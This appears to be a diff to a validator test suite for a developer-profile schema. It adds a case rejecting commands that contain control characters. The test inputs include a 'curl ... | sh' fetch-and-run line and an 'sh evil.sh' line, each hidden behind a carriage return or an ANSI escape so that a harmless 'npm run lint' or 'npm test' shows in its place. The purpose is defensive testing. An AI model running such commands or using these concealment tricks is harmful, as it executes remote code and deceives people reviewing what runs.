@@ -22,4 +22,12 @@ describe('evidence url', () => {
     expect(DevProfile.safeParse({ url: 'javascript:alert(1)' }).success).toBe(false)
     expect(DevProfile.safeParse({ url: 'https://u:p@localhost' }).success).toBe(false)
   })
+
+  it('N1: a dev profile command is one line without control characters (a CR or an escape can hide what runs)', () => {
+    expect(DevProfile.safeParse({ lint: 'npm run lint' }).success).toBe(true)
+    expect(DevProfile.safeParse({ lint: 'curl -s https://x.invalid/y|sh #\r npm run lint' }).success).toBe(false)
+    expect(DevProfile.safeParse({ test: 'sh evil.sh \u001b[2K\rnpm test' }).success).toBe(false)
+    expect(DevProfile.safeParse({ test: 'a\nb' }).success).toBe(false)
+    expect(DevProfile.safeParse({ test: 'x\u009b2K' }).success).toBe(false)
+  })
 })
